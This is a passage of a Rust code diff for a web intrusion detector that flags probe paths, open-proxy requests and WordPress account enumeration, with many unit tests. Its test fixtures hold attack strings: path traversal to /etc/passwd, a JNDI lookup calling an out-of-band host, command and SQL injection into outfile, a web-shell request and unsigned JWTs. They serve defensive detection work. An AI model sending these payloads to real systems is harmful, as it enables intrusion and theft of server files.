-                return None;
+            None => (
+                event.metadata.get("target_host").map(|h| {
+                    let scheme = event.metadata.get("target_scheme").map_or("http", String::as_str);
+                    (scheme.to_ascii_lowercase(), authority_host(h))
+                }),
+                logged_target.as_str(),
+            ),
+        };
+        let request_path = origin_target;
+        let mut proxy_soft: Option<String> = None;
+        if self.agent_marks {
+            let method = event.metadata.get("method").map_or("", String::as_str);
+            let hard = if method.eq_ignore_ascii_case("CONNECT") {
+                Some("CONNECT".to_string())
+            } else {
+                match &proxied {
+                    Some((scheme, _)) if scheme != "http" && scheme != "https" => {
+                        Some(format!("{scheme}://"))
+                    }
+                    Some((_, host)) if is_proxy_judge_host(host) => Some(host.clone()),
+                    Some((_, host)) if PROXY_DEAD_STATUSES.contains(&status) => {
+                        proxy_soft = Some(host.clone());
+                        None
+                    }
+                    _ => None,
+                }
+            };
+            if let Some(what) = hard {
+                // A scheme or host name is the sender's text; the reason is
+                // kept with the ban and sent to peers.
+                let what = label_text(&what);
+                return Some(DetectionSignal {
+                    source_ip: subject,
+                    severity: 200,
+                    confidence: 0.95,
+                    reason: format!("Path probe: open-proxy probe '{what}' from {ip}"),
+                    evidence_hash: Self::compute_evidence_hash(&ip, &format!("proxy:{what}")),
+                    suggested_action: Action::Ban(self.ban_duration),
+                    detector_name: self.name().to_string(),
+                    timestamp: event.timestamp,
+                });
             }
-            self.payload_match(&log_hex_to_percent(r))
-                .map(|(_, m)| ("referer payload", m))
-        });
+        }
+
+        let ans = Answer::of(status, &event.event_type);
+        let site = Self::site_key(event);
+        if status == 200 && is_wp_admin_screen(request_path) {
+            self.editor_seen(subject, site, event.timestamp);
+        }
+        let hit = self
+            .match_target(request_path, ans)
+            .or_else(|| {
+                if !self.inspect_referer {
+                    return None;
+                }
+                let r = event.metadata.get("referer")?;
+                let lc = r.trim_start().to_ascii_lowercase();
+                if BROWSER_REFERER_SCHEMES.iter().any(|s| lc.starts_with(s)) {
+                    return None;
+                }
+                self.payload_match(&log_hex_to_percent(r))
+                    .map(|(_, m)| ("referer payload", m))
+            });
 
         let Some((kind, matched)) = hit else {
-            // Soft reconnaissance tier.
-            let (id, pat) = self.soft_match(request_path)?;
+            // Soft reconnaissance tier: enumerated accounts count per value,
+            // the listed patterns once each. An absolute-form target is
+            // judged as its origin form first, or writing the site's own
+            // name in front of every path would fold a whole sweep into one
+            // hit; only a request with nothing else to it counts as a proxy
+            // request, under one id for every host (the site's own names,
+            // `www.` and bare, must not add up).
+            let is_editor = || self.is_editor(subject, site, event.timestamp);
+            let account = (self.user_enumeration && !self.soft_window.is_zero())
+                .then(|| user_enumeration(request_path, ans))
+                .flatten();
+            if account.is_some() && is_editor() {
+                return None;
+            }
+            // What a tool asks and a site refuses, without being proof: a
+            // generic "does a missing page answer 404" request, a name the
+            // frameworks use that ordinary content can carry too. The name
+            // comes after the listed patterns: one of them anywhere in the
+            // query must not fold a sweep of listed paths into one hit.
+            let agentish = self.agent_marks && ans.refused && !self.soft_window.is_zero();
+            let (p, q) = split_target(request_path);
+            let p_lc = agentish.then(|| percent_decode(p).to_lowercase());
+            let control = || {
+                p_lc.as_deref().filter(|p| control_like_path(p)).map(|_| {
+                    (dynamic_soft_id("control-like request"), "control-like request".to_string())
+                })
+            };
+            let weak = || {
+                let p = p_lc.as_deref()?;
+                let weak = agent_target_marker(p, true).or_else(|| {
+                    (!q.is_empty()).then(|| agent_target_marker(&decode_query(q).to_lowercase(), false))?
+                });
+                matches!(weak, Some(TargetMark::Weak(_)))
+                    .then(|| (dynamic_soft_id("agent-like name"), "agent-like name".to_string()))
+            };
+            let listed = || {
+                self.soft_match(request_path, ans)
+                    .filter(|(_, pat)| !(ACCOUNT_SOFT_PATTERNS.contains(&pat.as_str()) && is_editor()))
+            };
+            let (id, pat) = account
+                .map(|label| (dynamic_soft_id(&label), label))
+                .or_else(control)
+                .or_else(listed)
+                .or_else(weak)
+                .or_else(|| {
+                    proxy_soft.map(|h| {
+                        (dynamic_soft_id("proxy request"), format!("proxy request for {}", label_text(&h)))
+                    })
+                })?;
             let n = self.soft_record(subject, id, event.timestamp)?;
             let reason = format!(
                 "Path probe: reconnaissance '{pat}' from {ip} ({n} distinct in {} min)",
@@ -1242,12 +1959,15 @@ mod tests {
             "/mcp-news",
             "/blog/mcp",
             "/mcp/tools/list",
-            "/.well-known/mcp",
             "/llms.txt",
-            "/sse",
             "/v1/models/extra",
         ] {
             assert!(hit(&det, p).is_none(), "{p} must not match");
+        }
+        // Discovery endpoints score as reconnaissance, they do not ban alone.
+        for p in ["/.well-known/mcp", "/sse"] {
+            let s = hit(&det, p).unwrap_or_else(|| panic!("{p} must score"));
+            assert_eq!(s.severity, SOFT_SEVERITY, "{p}");
         }
     }
 
@@ -1264,9 +1984,14 @@ mod tests {
             assert!(s.reason.contains("exact path"), "{}", s.reason);
             assert_eq!(s.suggested_action, Action::Ban(Duration::from_secs(259_200)));
         }
+        // The suffix changes from run to run: the stem is what counts.
         for p in ["/zzz-nonexistent-xyz1234", "/blog/zzz-nonexistent-xyz123"] {
-            assert!(hit(&det, p).is_none(), "{p} must not match");
+            let s = hit(&det, p).unwrap_or_else(|| panic!("{p} must match"));
+            assert!(s.reason.contains("control request"), "{}", s.reason);
         }
+        // A control request nobody's tool owns is reconnaissance, not a ban.
+        let s = hit(&det, "/zzz/nonexistent").expect("scored");
+        assert_eq!(s.severity, SOFT_SEVERITY);
     }
 
     #[test]
@@ -1666,14 +2391,26 @@ mod tests {
         assert_eq!(w(&first), 36);
         assert!(first.reason.contains("reconnaissance"));
         assert!(d.process(&ev_full("100.64.8.1", "/readme.html", None, now)).is_none());
-        let a = d.process(&ev_full("100.64.8.1", "/?rest_route=/wp/v2/users&per_page=30", None, now)).unwrap();
+        // (The users listing counts when the site refuses it; served, it is
+        // the block editor of someone logged in.)
+        let mut listing = ev_full("100.64.8.1", "/?rest_route=/wp/v2/users&per_page=30", None, now);
+        listing.metadata.insert("status_code".to_string(), "404".to_string());
+        let a = d.process(&listing).unwrap();
         let b = d.process(&ev_full("100.64.8.1", "/openapi.json", None, now)).unwrap();
         assert!(w(&first) + w(&a) + w(&b) >= 100);
-        // Anchored parameter names; single user pages are not recon.
+        // Anchored parameter names; one user page is one hit (36), far from
+        // a ban, and each further id is another.
         assert!(d.process(&ev_full("100.64.8.2", "/?post_author=1", None, now)).is_none());
-        assert!(d.process(&ev_full("100.64.8.2", "/wp-json/wp/v2/users/1", None, now)).is_none());
-        assert!(d.process(&ev_full("100.64.8.2", "/?author=2", None, now)).is_some());
-        // Window expiry resets the set.
+        let refused = |path: &str| {
+            let mut e = ev_full("100.64.8.2", path, None, now);
+            e.metadata.insert("status_code".to_string(), "404".to_string());
+            e
+        };
+        let one = d.process(&refused("/wp-json/wp/v2/users/1")).unwrap();
+        assert_eq!(w(&one), 36);
+        assert!(d.process(&refused("/wp-json/wp/v2/users/1")).is_none());
+        assert!(d.process(&refused("/?author=2")).is_some());
+        // A hit counts again once its signal has left the window.
         let later = now + chrono::Duration::seconds(DEFAULT_SOFT_WINDOW_SECS as i64 + 1);
         assert!(d.process(&ev_full("100.64.8.1", "/readme.html", None, later)).is_some());
     }
@@ -1703,5 +2440,919 @@ mod tests {
         d2.process(&ev_full("100.64.1.5", "/readme.html", None, now));
         d2.process(&ev_full("100.64.2.5", "/.env", None, now));
         assert!(!dir.path().join("wave2").exists());
+    }
+
+    fn req(path: &str, method: &str, status: u16) -> NormalizedEvent {
+        let mut e = make_http_event("100.64.0.7", path, EventType::Http4xx);
+        e.metadata.insert("method".into(), method.into());
+        e.metadata.insert("status_code".into(), status.to_string());
+        e
+    }
+
+    #[test]
+    fn agent_control_requests_and_markers_ban_at_once() {
+        let det = PathProbeDetector::new();
+        for path in [
+            "/zzz-nonexistent-404",
+            "/zzz-nonexistent-probe-12345.txt",
+            "/api/zzz_nonexistent_abc.txt",
+            "/Notexist-xyz",
+            "/nonexistent-path-298770924.php",
+            "/uploads/artx_1a2b3c4d.php",
+            "/artex-canary-k3j2h1g0",
+            "/zzartx123.php",
+            "/search?q=1&f=/tmp/artex/o.txt",
+            "/.mcp.json",
+            "/.cursor/mcp.json",
+            "/.claude/settings.json",
+            "/api/v1/renewal-queue",
+            "/api/yield-api",
+            "/api/tags",
+            "/xmlrpc",
+            "/.bzr/branch/branch.conf",
+        ] {
+            let s = hit(&det, path).unwrap_or_else(|| panic!("no signal for {path}"));
+            assert_eq!(s.severity, 200, "{path}");
+        }
+        for path in [
+            "/sklep/smartex-farba-10l",
+            "/katalog/cartex",
+            "/artex-farba-biala-10l.html",
+            "/catalogsearch/result/?q=artex",
+            "/artexpo-2026/program",
+            "/ssearch",
+            "/llms.txt",
+            "/xmlrpcs",
+            "/blog/ship-order-status",
+            "/media/catalog/product/k/a/kartex_outlet_1.jpg",
+            "/?utm_campaign=smartex_outdoor_2027",
+            "/cgi-bin/koha/opac-search.pl?q=artx",
+            "/catalogsearch/result/?q=ARTX+2000",
+            "/interact.shtml",
+            "/szukaj?q=co+to+jest+webhook.site",
+            "/szukaj?q=czekaj....//",
+            "/.well-known/resource-that-should-not-exist-whose-status-code-should-not-be-200/",
+        ] {
+            assert!(hit(&det, path).is_none(), "{path}");
+        }
+        // The staging directory of a documented intrusion, other frameworks'
+        // control requests and canaries.
+        for path in [
+            "/zz9911b/c.php",
+            "/this-path-does-not-exist-raptor-probe",
+            "/nrsplt_baseline_404_check_9x7",
+            "/bs-nonexistent-k3j2h1",
+            "/callback?code=AAAA&state=notvalidb64!!",
+            "/p?t=eyJhbGciOiJOb25lIiwidHlwIjoiSldUIn0.e30.",
+            "/shell.php?k=x9f3c2b7e&c=id",
+            "/search?q=hexstrikeXSSTest123",
+            "/?rdmncb=1",
+        ] {
+            let s = hit(&det, path).unwrap_or_else(|| panic!("no signal for {path}"));
+            assert_eq!(s.severity, 200, "{path}");
+        }
+        // Generic "missing page" words: one scored hit, however many variants.
+        let det = PathProbeDetector::new();
+        let a = det.process(&req("/a/nonexistent", "GET", 404)).expect("scored");
+        assert_eq!(a.severity, SOFT_SEVERITY);
+        assert!(det.process(&req("/this-page-does-not-exist-41", "GET", 404)).is_none());
+        // ...and nothing when the site serves a page of that name.
+        let det = PathProbeDetector::new();
+        assert!(det.process(&req("/blog/the-nonexistent-knight", "GET", 200)).is_none());
+    }
+
+    #[test]
+    fn paths_an_application_may_serve_are_probes_only_when_refused() {
+        for path in ["/api/tags", "/v1/chat/completions", "/jsonrpc", "/xmlrpc", "/ship-order", "/api/yield-api"] {
+            let det = PathProbeDetector::new();
+            // Served, revalidated, redirected (to https, to a trailing
+            // slash), rate-limited or hung up on: not a refusal.
+            for status in [200, 204, 304, 301, 302, 429, 499, 500] {
+                assert!(det.process(&req(path, "GET", status)).is_none(), "{path} {status}");
+            }
+            for status in [404, 403, 444] {
+                let det = PathProbeDetector::new();
+                let s = det.process(&req(path, "GET", status)).unwrap_or_else(|| panic!("{path} {status}"));
+                assert_eq!(s.severity, 200, "{path}");
+            }
+        }
+        // A served name does not hide what else is in the request.
+        let det = PathProbeDetector::new();
+        for target in [
+            "/index.php/ship-order?file=../../../../etc/passwd",
+            "/ship-order/.env",
+            "/ship-order/.git/config",
+            "/api/tags?x=${jndi:ldap://x.oast.fun/a}",
+            "/xmlrpc?cmd=cat+/etc/passwd",
+            "/yield-api/wp-content/uploads/x.php",
+            "/cgi-bin/koha/opac-search.pl/ship-order?q=1'+union+select+load_file('/etc/passwd')",
+        ] {
+            let s = det.process(&req(target, "GET", 200)).unwrap_or_else(|| panic!("no signal for {target}"));
+            assert_eq!(s.severity, 200, "{target}");
+            assert!(!s.reason.contains("wordlist word"), "{}", s.reason);
+        }
+        // A listed probe path stays one whatever the answer.
+        let det = PathProbeDetector::new();
+        assert!(det.process(&req("/.mcp.json", "GET", 200)).is_some());
+    }
+
+    #[test]
+    fn new_payload_patterns() {
+        let det = PathProbeDetector::new();
+        for path in [
+            "/p?u=http://abc123.oast.fun/x",
+            "/p?cb=https://webhook.site/3f1c",
+            "/p?id=1;EXEC+xp_cmdshell+'id'",
+            "/p?id=1+union+select+1+into+outfile+'/var/www/x.php'",
+            "/p?token=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.e30.",
+            "/p?f=%c0%ae%c0%ae/%c0%ae%c0%ae/etc/hosts",
+            "/app/..;/manager/html",
+            "/p?page=/tmp/sess_abcdef0123456789",
+        ] {
+            assert!(hit(&det, path).is_some(), "{path}");
+        }
+        // A catalogue search in plain words is not a payload.
+        assert!(hit(&det, "/cgi-bin/koha/opac-search.pl?q=report+from+program+committee").is_none());
+        assert!(hit(&det, "/upload_file.php").is_none());
+    }
+
+    #[test]
+    fn connect_and_foreign_absolute_targets_are_proxy_probes() {
+        let det = PathProbeDetector::new();
+        let s = det.process(&req("ip.cypher.rest:443", "CONNECT", 400)).expect("CONNECT");
+        assert!(s.reason.contains("open-proxy probe"), "{}", s.reason);
+        assert_eq!(s.severity, 200);
+        let s = det.process(&req("http://httpbin.org/get", "GET", 400)).expect("judge host");
+        assert!(s.reason.contains("httpbin.org"), "{}", s.reason);
+        assert!(det.process(&req("icap://icap-server.example/server?arg=87", "GET", 400)).is_some());
+        // The parser's origin-form path plus its target_host metadata.
+        let mut e = req("/get", "GET", 400);
+        e.metadata.insert("target_host".into(), "httpbin.org".into());
+        assert!(det.process(&e).is_some());
+    }
+
+    #[test]
+    fn absolute_form_for_the_site_itself_is_matched_as_its_path() {
+        let det = PathProbeDetector::new();
+        // Served or redirected: an ordinary request written in absolute form.
+        assert!(det.process(&req("http://shop.example.org/?p=1337", "GET", 301)).is_none());
+        assert!(det.process(&req("http://shop.example.org/kontakt", "GET", 200)).is_none());
+        // The same form does not hide a probe path.
+        let s = det.process(&req("http://shop.example.org/wp-login.php", "GET", 200)).expect("prefix path");
+        assert!(s.reason.contains("/wp-login.php"), "{}", s.reason);
+        assert!(det.process(&req("http://shop.example.org/mcp", "GET", 404)).is_some());
+    }
+
+    #[test]
+    fn unserved_absolute_targets_for_other_hosts_score_once() {
+        let det = PathProbeDetector::new();
+        let a = det.process(&req("http://one.example.net/", "GET", 400)).expect("first");
+        assert_eq!(a.severity, SOFT_SEVERITY);
+        assert!(a.reason.contains("one.example.net"), "{}", a.reason);
+        // More host names add nothing: `www.` and the bare name of the site
+        // itself would otherwise add up.
+        assert!(det.process(&req("http://one.example.net/again", "GET", 404)).is_none());
+        assert!(det.process(&req("http://two.example.net/", "GET", 400)).is_none());
+        assert!(det.process(&req("http://www.two.example.net/favicon.ico", "GET", 404)).is_none());
+        // A dropped connection (444) is a refusal too.
+        let det = PathProbeDetector::new();
+        assert!(det.process(&req("http://ip-check.example.net/ip", "GET", 444)).is_some());
+        // Served or redirected: indistinguishable from the site's own name.
+        let det = PathProbeDetector::new();
+        assert!(det.process(&req("http://shop.example.org/", "GET", 301)).is_none());
+    }
+
+    #[test]
+    fn wordpress_account_enumeration_counts_per_value() {
+        let det = PathProbeDetector::new();
+        let a = det.process(&req("/?author=1", "GET", 301)).expect("author=1");
+        assert_eq!(a.severity, SOFT_SEVERITY);
+        assert!(det.process(&req("/?author=1", "GET", 301)).is_none(), "repeat");
+        assert!(det.process(&req("/?author=2", "GET", 301)).is_some());
+        let c = det.process(&req("/?author=3", "GET", 404)).expect("author=3");
+        assert!(c.reason.contains("3 distinct"), "{}", c.reason);
+
+        let det = PathProbeDetector::new();
+        assert!(det.process(&req("/wp-json/wp/v2/users/1", "GET", 401)).is_some());
+        assert!(det.process(&req("/wp-json/wp/v2/users/2", "GET", 404)).is_some());
+        assert!(det.process(&req("/index.php?rest_route=/wp/v2/users/3", "GET", 401)).is_some());
+        assert!(det.process(&req("/index.php?rest_route=%2Fwp%2Fv2%2Fusers%2F3", "GET", 401)).is_none());
+
+        let det = PathProbeDetector::new();
+        assert!(det.process(&req("/wp-json/wp/v2/users?per_page=1&page=1", "GET", 401)).is_some());
+        assert!(det.process(&req("/wp-json/wp/v2/users?per_page=1&page=2", "GET", 401)).is_some());
+        assert!(det.process(&req("/wp-json/wp/v2/users?search=adm", "GET", 401)).is_some());
+    }
+
+    #[test]
+    fn editors_and_admin_screens_are_not_enumeration() {
+        let det = PathProbeDetector::new();
+        // The block editor, served to a logged-in editor: it asks for the
+        // authors of the posts it opens, with either context.
+        for id in 1..=6 {
+            for q in ["context=edit&_locale=user", "context=view&_fields=id%2Cname&_locale=user"] {
+                let p = format!("/wp-json/wp/v2/users/{id}?{q}");
+                assert!(det.process(&req(&p, "GET", 200)).is_none(), "{p}");
+            }
+        }
+        // Its author search is the pre-existing single generic hit, however
+        // many letters are typed.
+        let mut hits = 0;
+        for s in ["j", "ja", "jan", "jank"] {
+            let p = format!("/wp-json/wp/v2/users?who=authors&per_page=50&_fields=id%2Cname&context=view&search={s}&_locale=user");
+            hits += usize::from(det.process(&req(&p, "GET", 200)).is_some());
+        }
+        assert_eq!(hits, 0);
+        // An author archive on a site with plain permalinks is served.
+        for id in 1..=5 {
+            assert!(det.process(&req(&format!("/?author={id}"), "GET", 200)).is_none(), "{id}");
+        }
+        // The same request refused is an anonymous caller.
+        assert!(det.process(&req("/wp-json/wp/v2/users/7?context=edit", "GET", 401)).is_some());
+        // Post lists filtered by author in wp-admin stay one generic hit.
+        let det = PathProbeDetector::with_config(vec!["/.env".into()], Duration::from_secs(60))
+            .with_soft_tier(
+                default_soft_paths(),
+                default_soft_query_patterns(),
+                Duration::from_secs(1800),
+                Duration::from_secs(86_400),
+            )
+            .with_user_enumeration(true);
+        // Served dashboard screens are a logged-in user's: no hit at all.
+        for id in 3..=5 {
+            let p = format!("/wp-admin/edit.php?post_type=post&author={id}");
+            assert!(det.process(&req(&p, "GET", 200)).is_none(), "{p}");
+        }
+        // The session of that user expired: still the editor.
+        assert!(det.process(&req("/wp-admin/edit.php?post_type=post&author=3", "GET", 302)).is_none());
+        // Anyone else is sent to the login page: the one generic hit it
+        // always was, whatever the value.
+        let mut other = req("/wp-admin/edit.php?post_type=post&author=3", "GET", 302);
+        other.source_ip = "100.64.77.2".parse().unwrap();
+        assert!(det.process(&other).is_some());
+        let mut other = req("/wp-admin/edit.php?post_type=post&author=4", "GET", 302);
+        other.source_ip = "100.64.77.2".parse().unwrap();
+        assert!(det.process(&other).is_none());
+    }
+
+    #[test]
+    fn logged_in_users_refused_by_wordpress_are_not_enumeration() {
+        // WordPress answers 403 to a logged-in user who may not see a record
+        // (an editor's author blocks, an expired nonce) and 401 to anonymous
+        // callers: a lookup answered 403 is not an enumerated id. Without
+        // the proof of a served dashboard screen the generic patterns still
+        // count once each (no ban); with it nothing counts, see
+        // `a_logged_in_editor_refused_by_wordpress_is_not_a_walk`.
+        let det = PathProbeDetector::new();
+        for id in [2, 5, 7, 9] {
+            let p = format!("/wp-json/wp/v2/users/{id}?context=edit&_locale=user");
+            assert!(det.process(&req(&p, "GET", 403)).is_none(), "{p}");
+        }
+        // The author search is the one generic hit of the users collection
+        // (as when it is served), not one per typed letter.
+        let mut hits = Vec::new();
+        for s in ["j", "ja", "jan"] {
+            let p = format!("/wp-json/wp/v2/users?who=authors&search={s}&_locale=user");
+            hits.extend(det.process(&req(&p, "GET", 403)));
+        }
+        assert_eq!(hits.len(), 1);
+        assert!(hits[0].reason.contains("'/wp-json/wp/v2/users'"), "{}", hits[0].reason);
+        // The current user's own record is not an enumerated id at all.
+        assert!(det.process(&req("/wp-json/wp/v2/users/me?_locale=user", "GET", 401)).is_none());
+        // The same lookups refused to an anonymous caller count.
+        let det = PathProbeDetector::new();
+        assert!(det.process(&req("/wp-json/wp/v2/users/2?context=edit", "GET", 401)).is_some());
+        assert!(det.process(&req("/wp-json/wp/v2/users/5", "GET", 404)).is_some());
+        let s = det.process(&req("/wp-json/wp/v2/users/7", "GET", 401)).expect("third id");
+        assert!(s.reason.contains("3 distinct"), "{}", s.reason);
+        // Dashboard screens served to a logged-in user: list filters are not
+        // reconnaissance, on a multisite network either. (A host with a
+        // WordPress keeps /wp-admin out of its `paths`.)
+        let host = || {
+            PathProbeDetector::with_config(vec!["/.env".into()], Duration::from_secs(60))
+                .with_soft_tier(
+                    default_soft_paths(),
+                    default_soft_query_patterns(),
+                    Duration::from_secs(1800),
+                    Duration::from_secs(86_400),
+                )
+                .with_user_enumeration(true)
+        };
+        let det = host();
+        for p in [
+            "/wp-admin/edit.php?post_type=post&author=3",
+            "/wp-admin/upload.php?author=4",
+            "/blog/wp-admin/edit.php?author=5",
+            "/wp-admin/network/users.php?author=6",
+        ] {
+            assert!(det.process(&req(p, "GET", 200)).is_none(), "{p}");
+        }
+        // Not served (sent to the login page), or an endpoint open to all: as before.
+        let det = host();
+        assert!(det.process(&req("/wp-admin/edit.php?author=3", "GET", 302)).is_some());
+        let det = host();
+        assert!(det.process(&req("/wp-admin/admin-ajax.php?action=x&author=3", "GET", 403)).is_some());
+        // Served, a request about accounts is never reconnaissance: the
+        // block editor lists authors and filters posts by author all day.
+        // Slowed down or failed, it says nothing about who asked.
+        let det = host();
+        for p in [
+            "/wp-json/wp/v2/users?context=view&who=authors&per_page=50&_locale=user",
+            "/wp-json/wp/v2/posts?author=3&per_page=10",
+            "/?rest_route=/wp/v2/users&per_page=100",
+            "/wp-admin/admin-ajax.php?action=x&author=3",
+        ] {
+            for status in [200, 304, 429, 499, 502, 504] {
+                assert!(det.process(&req(p, "GET", status)).is_none(), "{p} {status}");
+            }
+        }
+        // An answer that says nothing about who asked (slowed down, hung
+        // up, gateway error, redirect) is not an enumerated id either: a
+        // logged-in editor behind a failing backend must not add up.
+        let det = host();
+        for status in [301, 429, 499, 502, 504] {
+            for id in 1..=4 {
+                let p = format!("/wp-json/wp/v2/users/{id}?context=edit");
+                let s = det.process(&req(&p, "GET", status));
+                assert!(s.is_none(), "{p} {status}: {:?}", s.map(|s| s.reason));
+            }
+        }
+    }
+
+    #[test]
+    fn enumeration_is_read_the_way_wordpress_reads_it() {
+        let req = |path: &str, status: u16| {
+            let mut e = make_http_event("100.64.50.9", path, EventType::Http4xx);
+            e.metadata.insert("status_code".to_string(), status.to_string());
+            e
+        };
+        let host = || {
+            PathProbeDetector::with_config(vec!["/.env".into()], Duration::from_secs(60))
+                .with_soft_tier(
+                    default_soft_paths(),
+                    default_soft_query_patterns(),
+                    Duration::from_secs(1800),
+                    Duration::from_secs(86_400),
+                )
+                .with_user_enumeration(true)
+        };
+        // Every walk below is five accounts; each must be five hits however
+        // it is spelled.
+        let walks: [(&str, u16, fn(u32) -> String); 10] = [
+            ("plain", 301, |n| format!("/?author={n}")),
+            ("leading zeros beyond nine digits", 301, |n| format!("/?author=000000000{n}")),
+            ("junk around the digits", 404, |n| format!("/?author={n}abc")),
+            ("pinned first value", 301, |n| format!("/?author=1&author={}", n + 1)),
+            ("language prefix", 301, |n| format!("/en/?author={n}")),
+            ("install one directory down", 301, |n| format!("/blog/?author={n}")),
+            ("rest id with zeros", 401, |n| format!("/wp-json/wp/v2/users/000000000{n}")),
+            ("rest.route", 401, |n| format!("/?rest.route=/wp/v2/users/{n}")),
+            ("pinned rest_route", 401, |n| format!("/?rest_route=/wp/v2/users/1&rest%20route=/wp/v2/users/{}", n + 1)),
+            ("pinned search", 401, |n| format!("/wp-json/wp/v2/users?search=a&search=x{n}")),
+        ];
+        for (what, status, make) in walks {
+            let det = host();
+            let hits = (1..=5).filter(|n| det.process(&req(&make(*n), status)).is_some()).count();
+            assert_eq!(hits, 5, "{what}");
+        }
+        // The same account in two spellings of the value is one hit.
+        let det = host();
+        assert!(det.process(&req("/?author=7", 301)).is_some());
+        assert!(det.process(&req("/?author=007", 301)).is_none());
+        assert!(det.process(&req("/?x=1&author=7x", 301)).is_none());
+        // The same question by another route is another step: a site
+        // answers under one of them, a tool that was refused tries the rest.
+        let det = host();
+        let routes = [
+            "/wp-json/wp/v2/users?_fields=slug&per_page=100&page=1",
+            "/?rest_route=/wp/v2/users&_fields=slug&per_page=100&page=1",
+            "/index.php?rest_route=/wp/v2/users&_fields=slug&per_page=100&page=1",
+            "/index.php/wp-json/wp/v2/users?_fields=slug&per_page=100&page=1",
+            "/wp-json/wp/v2/users",
+            "/?rest_route=/wp/v2/users",
+        ];
+        let hits = routes.iter().filter(|p| det.process(&req(p, 404)).is_some()).count();
+        assert_eq!(hits, routes.len());
+        // ... and asked twice by the same route it is one.
+        assert!(det.process(&req("/wp-json/wp/v2/users?context=edit&_fields=slug&per_page=100&page=1", 404)).is_none());
+        assert!(det.process(&req("/wp-json/wp/v2/users/?per_page=5", 401)).is_none());
+        // A long constant first filter does not make every listing the same.
+        let det = host();
+        let pad = "a".repeat(80);
+        let hits = (1..=4)
+            .filter(|n| det.process(&req(&format!("/wp-json/wp/v2/users?search={pad}&page={n}"), 401)).is_some())
+            .count();
+        assert_eq!(hits, 4);
+        // An array parameter, another parameter name, no digits, a name
+        // with a year, a screen of the dashboard, a list of posts in the
+        // REST API: not an account id.
+        let det = host();
+        for p in [
+            "/?author[]=3",
+            "/?coauthor=3",
+            "/?author=jan",
+            "/szukaj?author=kowalski+1950",
+            "/wp-admin/edit.php?author=3",
+            "/wp-json/wp/v2/posts?author=3&per_page=10",
+            "/?rest_route=/wp/v2/posts&author=3",
+        ] {
+            let s = det.process(&req(p, 301));
+            assert!(s.as_ref().is_none_or(|s| !s.reason.contains("wp author=")), "{p}: {:?}", s.map(|s| s.reason));
+        }
+        // WordPress redirects to the author's page from any page that takes
+        // the parameter: the walk counts wherever it is asked. The slash
+        // added to a path is not a second step.
+        let det = host();
+        let hits = (1..=5).filter(|n| det.process(&req(&format!("/category/news/?author={n}"), 301)).is_some()).count();
+        assert_eq!(hits, 5);
+        let det = host();
+        assert!(det.process(&req("/aktualnosci?author=3", 301)).is_some());
+        assert!(det.process(&req("/aktualnosci/?author=3", 301)).is_none());
+    }
+
+    #[test]
+    fn enumeration_spellings_found_by_review() {
+        let req = |path: &str, status: u16| {
+            let mut e = make_http_event("100.64.50.12", path, EventType::Http4xx);
+            e.metadata.insert("status_code".to_string(), status.to_string());
+            e
+        };
+        let host = || {
+            PathProbeDetector::with_config(vec!["/.env".into()], Duration::from_secs(60))
+                .with_soft_tier(
+                    default_soft_paths(),
+                    default_soft_query_patterns(),
+                    Duration::from_secs(1800),
+                    Duration::from_secs(86_400),
+                )
+                .with_user_enumeration(true)
+        };
+        let many = "&a".repeat(1000);
+        // Five accounts each; none may fold into fewer than five hits.
+        let walks: Vec<(&str, u16, Box<dyn Fn(u32) -> String>)> = vec![
+            ("twenty zeros before the id", 301, Box::new(|n| format!("/?author=00000000000000000000{n}"))),
+            ("a hundred zeros", 301, Box::new(|n| format!("/?author={}{n}", "0".repeat(100)))),
+            ("rest id with twenty zeros", 401, Box::new(|n| format!("/wp-json/wp/v2/users/00000000000000000000{n}"))),
+            ("NUL after the name", 301, Box::new(|n| format!("/?author%00={n}"))),
+            ("an encoded & in another value", 301, Box::new(|n| format!("/?author={n}&x=%26author%3D1"))),
+            ("a category page", 301, Box::new(|n| format!("/category/news/?author={n}"))),
+            ("a paged front page", 301, Box::new(|n| format!("/page/1/?author={n}"))),
+            ("route in the query over the path", 401, Box::new(|n| format!("/wp-json/wp/v2/users/1?rest_route=/wp/v2/users/{}", n + 1))),
+            ("enveloped refusal", 200, Box::new(|n| format!("/wp-json/wp/v2/users/{n}?_envelope"))),
+            ("enveloped, encoded name", 200, Box::new(|n| format!("/wp-json/wp/v2/users/{n}?%5Fenvelope=1"))),
+            ("enveloped listing", 200, Box::new(|n| format!("/?rest_route=/wp/v2/users&_envelope[]=1&page={n}"))),
+            ("growing exclude list", 401, Box::new(|n| format!("/wp-json/wp/v2/users?exclude={}&per_page=1", "1,".repeat(n as usize)))),
+        ];
+        for (what, status, make) in &walks {
+            let det = host();
+            let hits = (1..=5).filter(|n| det.process(&req(&make(*n), *status)).is_some()).count();
+            assert_eq!(hits, 5, "{what}");
+        }
+        // Past PHP's default limit of parameters the site reads either the
+        // first value or the last, depending on its settings: the walk
+        // counts in both places.
+        for (what, make) in [
+            ("walk before the limit", Box::new(|n: u32| format!("/?author={n}{many}&author=1")) as Box<dyn Fn(u32) -> String>),
+            ("walk after the limit", Box::new(|n: u32| format!("/?author=1{many}&author={n}"))),
+        ] {
+            let det = host();
+            let hits = (2..=6).filter(|n| det.process(&req(&make(*n), 301)).is_some()).count();
+            assert_eq!(hits, 5, "{what}");
+        }
+        // A served lookup without the envelope is the editor's, as before.
+        let det = host();
+        for n in 1..=5 {
+            assert!(det.process(&req(&format!("/wp-json/wp/v2/users/{n}?context=edit"), 200)).is_none());
+            assert!(det.process(&req(&format!("/produkt/koperta-{n}?kolor=envelope"), 200)).is_none());
+        }
+    }
+
+    #[test]
+    fn the_editor_mark_takes_the_exact_dashboard_request() {
+        let host = || {
+            PathProbeDetector::with_config(vec!["/.env".into()], Duration::from_secs(60))
+                .with_soft_tier(
+                    default_soft_paths(),
+                    default_soft_query_patterns(),
+                    Duration::from_secs(1800),
+                    Duration::from_secs(86_400),
+                )
+                .with_user_enumeration(true)
+        };
+        let at = |ip: &str, vhost: &str, path: &str, status: u16, secs: i64| {
+            let mut e = make_http_event(ip, path, EventType::HttpRequest);
+            e.metadata.insert("status_code".to_string(), status.to_string());
+            e.metadata.insert("vhost".to_string(), vhost.to_string());
+            e.timestamp = chrono::DateTime::from_timestamp(1_798_300_000 + secs, 0).unwrap();
+            e
+        };
+        let walk = |det: &PathProbeDetector, ip: &str, vhost: &str| {
+            (1..=4)
+                .filter(|n| det.process(&at(ip, vhost, &format!("/wp-json/wp/v2/users/{n}"), 404, 10)).is_some())
+                .count()
+        };
+        // Pages an anonymous visitor is served: a search whose words end in
+        // a screen's name, a script with PATH_INFO, another case, a
